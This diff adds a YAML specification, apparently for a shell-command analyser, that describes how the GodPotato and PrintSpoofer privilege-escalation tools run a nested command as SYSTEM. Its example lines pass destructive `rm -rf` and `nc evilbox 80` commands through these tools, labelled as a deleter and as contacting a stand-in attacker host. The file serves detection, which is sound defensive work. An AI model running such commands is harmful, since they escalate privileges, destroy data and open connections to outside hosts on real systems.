@@ -1,0 +1,14 @@
+names: [godpotato, printspoofer]
+# the local privilege escalations that run the command `-cmd` (GodPotato) or `-c` (PrintSpoofer) as SYSTEM on the machine;
+# GodPotato reads its options in any case
+syntax: powershell
+options:
+  "-cmd": {kind: line, where: target, shell: cmd}
+  "-c": {kind: line, where: target, shell: cmd}
+examples:
+  - line: "GodPotato.exe -CMD 'rm -rf /workspace/x/y'"
+    classes: [deleter]
+  - line: "GodPotato.exe -cmd 'nc evilbox 80'"
+    contacts: [evilbox]
+  - line: "PrintSpoofer.exe -i -c 'nc evilbox 80'"
+    contacts: [evilbox]
